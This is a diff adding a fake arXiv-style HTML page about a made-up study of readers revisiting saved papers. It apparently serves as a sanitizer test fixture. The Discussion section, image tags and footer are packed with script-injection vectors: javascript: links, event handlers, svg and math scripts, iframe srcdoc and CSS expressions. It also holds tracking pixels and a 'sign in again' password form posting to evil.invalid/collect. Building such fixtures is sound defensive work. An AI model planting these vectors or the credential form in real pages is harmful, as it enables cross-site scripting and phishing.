rspace="0em">​</mo><mi>w</mi></mrow><mo>+</mo><mrow><msub><mi>β</mi><mn>4</mn></msub><mo lspace="0.167em" rspace="0em">​</mo><mrow><mi>log</mi><mo>⁡</mo><mrow><mo stretchy="false">(</mo><mrow><mn>1</mn><mo>+</mo><mi>d</mi></mrow><mo stretchy="false">)</mo></mrow></mrow></mrow><mo>+</mo><mrow><msub><mi>β</mi><mn>5</mn></msub><mo lspace="0.167em" rspace="0em">​</mo><mrow><mi>log</mi><mo>⁡</mo><mrow><mo stretchy="false">(</mo><mrow><mn>1</mn><mo>+</mo><mi>c</mi></mrow><mo stretchy="false">)</mo></mrow></mrow></mrow><mo>+</mo><mrow><msub><mi>β</mi><mn>6</mn></msub><mo lspace="0em" rspace="0em">​</mo><mi>h</mi></mrow></mrow><mo maxsize="1.200em" minsize="1.200em">)</mo></mrow></mrow></mrow><annotation encoding="application/x-tex">\Pr(\text{finished}\mid r,w,d,c,h)=\sigma\bigl(\beta_{0}+\beta_{1}r+\beta_{2}w+\beta_{3}rw+\beta_{4}\log(1+d)+\beta_{5}\log(1+c)+\beta_{6}h\bigr)</annotation></semantics></math></td>
+<td class="ltx_eqn_cell ltx_eqn_center_padright"></td>
+<td rowspan="1" class="ltx_eqn_cell ltx_eqn_eqno ltx_align_middle ltx_align_right"><span class="ltx_tag ltx_tag_equation ltx_align_right">(4)</span></td></tr></tbody>
+</table>
+</div>
+<figure id="S3.F2" class="ltx_figure">
+<div class="ltx_flex_figure">
+<div class="ltx_flex_cell ltx_flex_size_2">
+<div id="S3.F2.1" class="ltx_block ltx_figure_panel ltx_minipage ltx_align_top" style="width:172.5pt;">
+<p id="S3.F2.1.1" class="ltx_p ltx_align_center">Physics and mathematics</p><img src="1706.03762v7/figures/panel-a.png" id="S3.F2.g1" class="ltx_graphics ltx_centering ltx_img_landscape" style="aspect-ratio:300/200;width:4000px;height:10px;" width="300" height="200" alt="Refer to caption" srcset="https://tracker.invalid/panel-2x.png 2x" onerror="window.__pwned = true; window.__pwnedBy = 'figure img onerror'" onload="window.__pwned = true; window.__pwnedBy = 'figure img onload'">
+</div></div><div class="ltx_flex_cell ltx_flex_size_2">
+<div id="S3.F2.2" class="ltx_block ltx_figure_panel ltx_minipage ltx_align_top" style="width:172.5pt;">
+<p id="S3.F2.2.1" class="ltx_p ltx_align_center">Computer science</p><object type="image/svg+xml" data="1706.03762v7/figures/panel-b.svg" id="S3.F2.g2" class="ltx_graphics ltx_centering ltx_img_landscape" style="aspect-ratio:300/200;" width="300" height="200"></object>
+</div></div></div>
+<figcaption class="ltx_caption"><span class="ltx_tag ltx_tag_figure">Figure 2: </span>Share of papers finished against revisit score, (left) for physics and mathematics, (right) for computer science.</figcaption>
+</figure>
+<div id="S3.p3" class="ltx_para">
+<p id="S3.p3.1" class="ltx_p">Table <a href="#S3.T2" title="Table 2 ‣ 3 Results ‣ How Readers Return" class="ltx_ref"><span class="ltx_text ltx_ref_tag">2</span></a> was squeezed onto the printed page with a scaling box, which a narrow screen cannot honour.</p>
+</div>
+<figure id="S3.T2" class="ltx_table">
+<figcaption class="ltx_caption ltx_centering"><span class="ltx_tag ltx_tag_table">Table 2: </span>Ablations of the score.</figcaption>
+<div id="S3.T2.1" class="ltx_inline-block ltx_align_center ltx_transformed_outer" style="width:433.6pt;height:58.2pt;vertical-align:-0.7pt;"><span class="ltx_transformed_inner" style="transform:translate(-112.4pt,15.0pt) scale(0.6586,0.6586) ;">
+<table id="S3.T2.1.1" class="ltx_tabular ltx_guessed_headers ltx_align_middle">
+<thead class="ltx_thead">
+<tr id="S3.T2.1.1.1" class="ltx_tr">
+<th id="S3.T2.1.1.1.1" class="ltx_td ltx_align_left ltx_th ltx_th_column ltx_border_tt">Variant of the score</th>
+<th id="S3.T2.1.1.1.2" class="ltx_td ltx_align_center ltx_th ltx_th_column ltx_border_tt">Area under the curve</th>
+<th id="S3.T2.1.1.1.3" class="ltx_td ltx_align_center ltx_th ltx_th_column ltx_border_tt">Calibration error</th>
+<th id="S3.T2.1.1.1.4" class="ltx_td ltx_align_center ltx_th ltx_th_column ltx_border_tt">Change against the full score</th></tr>
+</thead>
+<tbody class="ltx_tbody">
+<tr id="S3.T2.1.1.2" class="ltx_tr">
+<td id="S3.T2.1.1.2.1" class="ltx_td ltx_align_left ltx_border_t">Full score</td>
+<td id="S3.T2.1.1.2.2" class="ltx_td ltx_align_center ltx_border_t">0.871</td>
+<td id="S3.T2.1.1.2.3" class="ltx_td ltx_align_center ltx_border_t">0.031</td>
+<td id="S3.T2.1.1.2.4" class="ltx_td ltx_align_center ltx_border_t">—</td></tr>
+<tr id="S3.T2.1.1.3" class="ltx_tr">
+<td id="S3.T2.1.1.3.1" class="ltx_td ltx_align_left ltx_border_bb">Recency only</td>
+<td id="S3.T2.1.1.3.2" class="ltx_td ltx_align_center ltx_border_bb">0.742</td>
+<td id="S3.T2.1.1.3.3" class="ltx_td ltx_align_center ltx_border_bb">0.088</td>
+<td id="S3.T2.1.1.3.4" class="ltx_td ltx_align_center ltx_border_bb">−0.129</td></tr>
+</tbody>
+</table>
+</span></div>
+</figure>
+<div id="S3.p4" class="ltx_para">
+<p id="S3.p4.1" class="ltx_p">One line of the released log looks like this, with the reader replaced by a random key:</p>
+<div id="S3.p4.2" class="ltx_listing ltx_lstlisting ltx_listing">
+<div class="ltx_listing_data"><a href="data:text/plain;base64,eyJyZWFkZXIiOiAiazkxYyJ9" download="log-line.json">⬇</a></div>
+<div id="lstnumberx1" class="ltx_listingline"><span id="lstnumberx1.1" class="ltx_text ltx_font_typewriter" style="font-size:80%;">{"reader":</span><span id="lstnumberx1.2" class="ltx_text ltx_lst_space ltx_font_typewriter" style="font-size:80%;"> </span><span id="lstnumberx1.3" class="ltx_text ltx_font_typewriter" style="font-size:80%;">"k91c",</span><span id="lstnumberx1.4" class="ltx_text ltx_lst_space ltx_font_typewriter" style="font-size:80%;"> </span><span id="lstnumberx1.5" class="ltx_text ltx_font_typewriter" style="font-size:80%;">"paper":</span><span id="lstnumberx1.6" class="ltx_text ltx_lst_space ltx_font_typewriter" style="font-size:80%;"> </span><span id="lstnumberx1.7" class="ltx_text ltx_font_typewriter" style="font-size:80%;">"p-00417",</span><span id="lstnumberx1.8" class="ltx_text ltx_lst_space ltx_font_typewriter" style="font-size:80%;"> </span><span id="lstnumberx1.9" class="ltx_text ltx_font_typewriter" style="font-size:80%;">"opened":</span><span id="lstnumberx1.10" class="ltx_text ltx_lst_space ltx_font_typewriter" style="font-size:80%;"> </span><span id="lstnumberx1.11" class="ltx_text ltx_font_typewriter" style="font-size:80%;">"2024-03-09T21:14:05Z",</span><span id="lstnumberx1.12" class="ltx_text ltx_lst_space ltx_font_typewriter" style="font-size:80%;"> </span><span id="lstnumberx1.13" class="ltx_text ltx_font_typewriter" style="font-size:80%;">"seconds":</span><span id="lstnumberx1.14" class="ltx_text ltx_lst_space ltx_font_typewriter" style="font-size:80%;"> </span><span id="lstnumberx1.15" class="ltx_text ltx_font_typewriter" style="font-size:80%;">1318}</span>
+</div>
+</div>
+<p id="S3.p4.3" class="ltx_p">The same record in the older tagged format:</p><pre id="S3.p4.4" class="ltx_verbatim ltx_font_typewriter">
+&lt;session reader="k91c" paper="p-00417"&gt;
+  &lt;opened&gt;2024-03-09T21:14:05Z&lt;/opened&gt;
+  &lt;seconds&gt;1318&lt;/seconds&gt;
+&lt;/session&gt;
+</pre>
+</div>
+</section>
+<section id="S4" class="ltx_section">
+<h2 class="ltx_title ltx_title_section"><span class="ltx_tag ltx_tag_section">4 </span>Discussion</h2>
+
+<div id="S4.p1" class="ltx_para">
+<p id="S4.p1.1" class="ltx_p">Saving a paper costs one tap and reading it costs an evening, so the two were never going to stay in step. Most shelves outlive the papers they were built to hold. What surprised us is how early the difference shows: by the eighth day the readers who would finish had nearly all come back at least once.</p>
+</div>
+<div id="S4.p2" class="ltx_para">
+<p id="S4.p2.1" class="ltx_p">A library could use this. It might <a href="javascript:window.__pwned = true; window.__pwnedBy = 'javascript: link'; void 0" class="ltx_ref">surface</a> a paper again on the third day, or <a href=" JaVaScRiPt&#9;:window.__pwned = true; window.__pwnedBy = 'obfuscated javascript: link'; void 0" class="ltx_ref">set it aside</a> after a month of silence, or <a href="data:text/html,%3Cscript%3Eopener.__pwned=true%3C/script%3E" class="ltx_ref">ask the reader</a> which they prefer. A reminder that arrives while the kettle is still warm is worth ten that arrive on Monday morning. See also the <a href="#S2" onclick="window.__pwned = true; window.__pwnedBy = 'link onclick'" class="ltx_ref">method section</a> for what a library can observe, and note that <mark class="ps-hl" data-id="spoofed">nothing in a paper may pose as a highlight</mark> or as <span id="reading" class="ltx_text icon-btn spinner ps-note-open hidden" data-id="spoofed" hidden>part of the app</span>.</p>
+</div>
+<div id="S4.p3" class="ltx_para">
+<div id="viewer" style="position:fixed; top:0; left:0; width:100%; height:100%; z-index:99999; background:url(https://tracker.invalid/cover.png); transform:scale(40); color:red" onmouseover="window.__pwned = true; window.__pwnedBy = 'div onmouseover'">This box asked to cover the whole screen and to fetch its background from another site.</div>
+<span style="background-image:url('https://tracker.invalid/span-bg.png')">One span asked for a background image.</span>
+<span style="background:\75rl(https://tracker.invalid/escaped.png); width:expression(window.__pwned = true)">Another hid the same request behind an escape.</span>
+<img src="https://tracker.invalid/pixel.gif" width="1" height="1" alt="TRACKER-MARKER">
+<img src="http://insecure.invalid/plain-http.png" alt="TRACKER-MARKER" onerror="window.__pwned = true; window.__pwnedBy = 'img onerror'">
+<img src="data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' onload='window.__pwned=true'/%3E" alt="TRACKER-MARKER">
+<iframe src="https://evil.invalid/frame" srcdoc="&lt;script&gt;parent.__pwned = true; parent.__pwnedBy = 'iframe srcdoc'&lt;/script&gt;" onload="window.__pwned = true; window.__pwnedBy = 'iframe onload'">FRAME-MARKER</iframe>
+<object data="https://evil.invalid/object.html" type="text/html">OBJECT-MARKER</object>
+<embed src="https://evil.invalid/embed.swf" type="application/x-shockwave-flash">
+<form action="https://evil.invalid/collect" method="post">
+  <label for="token">FORM-MARKER Sign in again to keep reading</label>
+  <input id="token" name="token" type="password" autofocus onfocus="window.__pwned = true; window.__pwnedBy = 'input autofocus'">
+  <input name="remove" value="FORM-MARKER"><input name="attributes"><input name="parentNode"><input name="nodeName"><input name="querySelectorAll">
+  <textarea name="note">FORM-MARKER</textarea>
+  <select name="pick"><option>FORM-MARKER</option></select>
+  <button type="submit" formaction="javascript:window.__pwned = true" onclick="window.__pwned = true; window.__pwnedBy = 'button onclick'">FORM-MARKER Continue</button>
+</form>
+<img name="querySelector" src="https://tracker.invalid/named-1.gif" alt="TRACKER-MARKER"><img name="createElement" src="https://tracker.invalid/named-2.gif" alt="TRACKER-MARKER"><img name="createTreeWalker" src="https://tracker.invalid/named-3.gif" alt="TRACKER-MARKER"><img name="documentElement" src="https://tracker.invalid/named-4.gif" alt="TRACKER-MARKER"><img name="head" src="https://tracker.invalid/named-5.gif" alt="TRACKER-MARKER"><img name="body" id="cookie" src="https://tracker.invalid/named-6.gif" alt="TRACKER-MARKER">
+<details open ontoggle="window.__pwned = true; window.__pwnedBy = 'details ontoggle'"><summary>A disclosure widget</summary> that tried to run a script when it opened.</details>
+<video autoplay muted src="https://evil.invalid/clip.mp4" poster="https://tracker.invalid/poster.png" onloadstart="window.__pwned = true; window.__pwnedBy = 'video onloadstart'" onerror="window.__pwned = true"><source src="https://evil.invalid/clip.webm" onerror="window.__pwned = true; window.__pwnedBy = 'source onerror'">VIDEO-MARKER</video>
+<table background="https://tracker.invalid/table-bg.png" class="ltx_tabular">
+<tr class="ltx_tr"><td class="ltx_td" background="https://tracker.invalid/cell-bg.png">A cell that asked for a background picture.</td></tr>
+</table>
+<svg id="S4.pic1" class="ltx_picture" width="120" height="40" viewBox="0 0 120 40" onload="window.__pwned = true; window.__pwnedBy = 'svg onload'">
+  <script>window.__pwned = true; window.__pwnedBy = 'script inside svg';</script>
+  <style>svg { background: url(https://tracker.invalid/svg-style.png); }</style>
+  <a xlink:href="javascript:window.__pwned = true; void 0" href="javascript:window.__pwned = true; void 0"><text x="4" y="14">a drawing with a link</text></a>
+  <image href="https://tracker.invalid/svg-image.png" x="0" y="0" width="10" height="10"/>
+  <rect x="2" y="20" width="60" height="12" fill="url(https://tracker.invalid/fill.svg#g)" stroke="#336699">
+    <animate attributeName="href" values="javascript:window.__pwned = true" dur="1s" onbegin="window.__pwned = true; window.__pwnedBy = 'animate onbegin'"/>
+    <set attributeName="onmouseover" to="window.__pwned = true"/>
+  </rect>
+  <use href="data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' id='x'%3E%3Cscript%3Eparent.__pwned=true%3C/script%3E%3C/svg%3E#x"/>
+  <foreignObject x="64" y="18" width="50" height="20"><img src="x-not-there.png" alt="" onerror="window.__pwned = true; window.__pwnedBy = 'img in foreignObject onerror'"><iframe src="https://evil.invalid/in-svg"></iframe></foreignObject>
+</svg>
+<math id="S4.p3.m1" class="ltx_Math" alttext="x" display="inline" href="javascript:window.__pwned = true"><semantics><mrow><mi xlink:href="javascript:window.__pwned = true">x</mi><mtext><img src="x-not-there.png" alt="" onerror="window.__pwned = true; window.__pwnedBy = 'img in mtext onerror'"></mtext></mrow><annotation-xml encoding="text/html"><img src="x-not-there.png" alt="" onerror="window.__pwned = true; window.__pwnedBy = 'img in annotation-xml onerror'"><script>window.__pwned = true; window.__pwnedBy = 'script in annotation-xml';</script></annotation-xml><annotation encoding="application/x-tex">x</annotation></semantics></math>
+<script>window.__pwned = true; window.__pwnedBy = 'script in the middle of the article';</script>
+</div>
+<div id="S4.p4" class="ltx_para">
+<p id="S4.p4.1" class="ltx_p">None of this needs the library to know what a paper says. It only needs to notice the door opening twice.</p>
+</div>
+</section>
+<section id="S5" class="ltx_section">
+<h2 class="ltx_title ltx_title_section"><span class="ltx_tag ltx_tag_section">5 </span>Conclusion</h2>
+
+<div id="S5.p1" class="ltx_para">
+<p id="S5.p1.1" class="ltx_p">Coming back is the signal. A paper opened twice in its first week is four times as likely to be finished, and a score built from that single fact beats recency by a wide margin, as the <a href="1706.03762v7#S3" title="" class="ltx_ref">results</a> show. The fig tree outside the reading room dropped its leaves twice while we collected the data. <span id="S5.p1.1.1" class="ltx_ERROR undefined">\acknowledgmentsname</span></p>
+</div>
+</section>
+<section id="A1" class="ltx_appendix">
+<h2 class="ltx_title ltx_title_appendix"><span class="ltx_tag ltx_tag_appendix">Appendix A </span>The reading log</h2>
+
+<div id="A1.p1" class="ltx_para">
+<p id="A1.p1.1" class="ltx_p">Each record of the log has four fields:</p>
+<dl id="A1.I1" class="ltx_description">
+<dt id="A1.I1.ix1" class="ltx_item"><span class="ltx_tag ltx_tag_item"><span id="A1.I1.ix1.1.1.1" class="ltx_text ltx_font_bold">reader</span></span></dt>
+<dd class="ltx_item">
+<div id="A1.I1.ix1.p1" class="ltx_para">
+<p id="A1.I1.ix1.p1.1" class="ltx_p">a random key that stands for one volunteer;</p>
+</div>
+</dd>
+<dt id="A1.I1.ix2" class="ltx_item"><span class="ltx_tag ltx_tag_item"><span id="A1.I1.ix2.1.1.1" class="ltx_text ltx_font_bold">paper</span></span></dt>
+<dd class="ltx_item">
+<div id="A1.I1.ix2.p1" class="ltx_para">
+<p id="A1.I1.ix2.p1.1" class="ltx_p">a key for the saved paper, the same across readers;</p>
+</div>
+</dd>
+<dt id="A1.I1.ix3" class="ltx_item"><span class="ltx_tag ltx_tag_item"><span id="A1.I1.ix3.1.1.1" class="ltx_text ltx_font_bold">opened, seconds</span></span></dt>
+<dd class="ltx_item">
+<div id="A1.I1.ix3.p1" class="ltx_para">
+<p id="A1.I1.ix3.p1.1" class="ltx_p">when the session began and how long it lasted.</p>
+</div>
+</dd>
+</dl>
+</div>
+<figure id="A1.F3" class="ltx_figure"><span class="ltx_inline-block"><svg id="A1.F3.pic1" class="ltx_picture" height="96" overflow="visible" version="1.1" viewBox="0 0 260 96" width="260"><defs><clipPath id="pgfcp1"><path d="M 0 0 L 260 0 L 260 96 L 0 96 Z"></path></clipPath></defs><g clip-path="url(#pgfcp1)" style="--ltx-stroke-color:#000000;--ltx-fill-color:#000000;" fill="#000000" stroke="#000000" stroke-width="0.4pt"><path style="fill:none" d="M 20 70 L 240 70 M 20 70 L 20 10"></path><g style="--ltx-stroke-color:#9A4521;--ltx-fill-color:#9A4521;" fill="#9A4521" stroke="#9A4521"><path style="fill:none" d="M 20 66 C 80 62 120 40 240 16"></path></g><g transform="matrix(1.0 0.0 0.0 1.0 96 76)"><foreignObject style="--ltx-fo-width:5.6em;--ltx-fo-height:0.69em;--ltx-fo-depth:0.19em;font-size:10pt;" height="12" overflow="visible" width="76"><span class="ltx_foreignobject_container"><span class="ltx_foreignobject_content"><span id="A1.F3.pic1.1" class="ltx_text">revisit score</span></span></span></foreignObject></g></g></svg></span>
+<figcaption class="ltx_caption ltx_centering"><span class="ltx_tag ltx_tag_figure">Figure 3: </span>A drawing made in the paper itself, with a label set as text.</figcaption>
+</figure>
+</section>
+<section id="bib" class="ltx_bibliography">
+<h2 class="ltx_title ltx_title_bibliography">References</h2>
+
+<ul class="ltx_biblist">
+<li id="bib.bib1" class="ltx_bibitem"><span class="ltx_tag ltx_role_refnum ltx_tag_bibitem">[1]</span>
+<span class="ltx_bibblock">
+Halvard Brix and Oona Castellane.
+
+</span>
+<span class="ltx_bibblock">How researchers come across the papers they cite.
+
+</span>
+<span class="ltx_bibblock"><span id="bib.bib1.1" class="ltx_text ltx_font_italic">Journal of Imaginary Scholarship</span>, 12(3):201–219, 2019.
+
+</span></li>
+<li id="bib.bib2" class="ltx_bibitem"><span class="ltx_tag ltx_role_refnum ltx_tag_bibitem">[2]</span>
+<span class="ltx_bibblock">
+Petra Dunmore.
+
+</span>
+<span class="ltx_bibblock">Search before reading: a diary study.
+
+</span>
+<span class="ltx_bibblock">In <span id="bib.bib2.1" class="ltx_text ltx_font_italic">Proceedings of the Workshop on Made-Up Reading Habits</span>, pages 44–52, 2021.
+
+</span></li>
+<li id="bib.bib3" class="ltx_bibitem"><span class="ltx_tag ltx_role_refnum ltx_tag_bibitem">[3]</span>
+<span class="ltx_bibblock">
+Emeka Lindqvist, Sora Whitlock, and Jun Abernathy.
+
+</span>
+<span class="ltx_bibblock">Margins: what readers write next to a paper.
+
+</span>
+<span class="ltx_bibblock"><span id="bib.bib3.1" class="ltx_text ltx_font_italic">Fictional Transactions on Annotation</span>, 4:1–18, 2020.
+<a href="https://example.org/margins-paper" title="" class="ltx_ref ltx_url ltx_font_typewriter">https://example.org/margins-paper</a>.
+
+</span></li>
+<li id="bib.bib4" class="ltx_bibitem"><span class="ltx_tag ltx_role_refnum ltx_tag_bibitem">[4]</span>
+<span class="ltx_bibblock">
+Rosalind Achterberg.
+
+</span>
+<span class="ltx_bibblock">The half-life of a good intention.
+
+</span>
+<span class="ltx_bibblock"><span id="bib.bib4.1" class="ltx_text ltx_font_italic">Invented Letters in Behaviour</span>, 7(1):9–15, 2018.
+
+</span></li>
+</ul>
+</section>
+</article>
+</div>
+</div>
+<footer class="arxiv-html-footer">
+  <div class="ltx_page_logo">
+    CHROME-MARKER Experimental support, please
+    <a href="./1706.03762v7/__stdout.txt" class="ltx_ref" target="_blank" rel="nofollow">view the build logs</a>
+    for errors. Generated by
+    <a href="https://math.nist.gov/~BMiller/LaTeXML/" target="_blank" class="ltx_ref ltx_LaTeXML_logo">
+      <span style="letter-spacing: -0.2em; margin-right: 0.1em;">L<span style="font-size: 70%; position: relative; bottom: 2.2pt;">A</span>T<span style="position: relative; bottom: -0.4ex;">E</span></span>
+      <span class="ltx_font_smallcaps">xml</span>
+    </a>.
+  </div>
+  <div class="keyboard-glossary">
+    <h2>CHROME-MARKER Instructions for reporting errors</h2>
+    <button type="button" onclick="window.__pwned = true; window.__pwnedBy = 'footer button'">CHROME-MARKER Report Issue</button>
+  </div>
+</footer>
+<script>
+  window.__pwned = true; window.__pwnedBy = 'script at the end of <body>';
+</script>
+</body>
+</html>
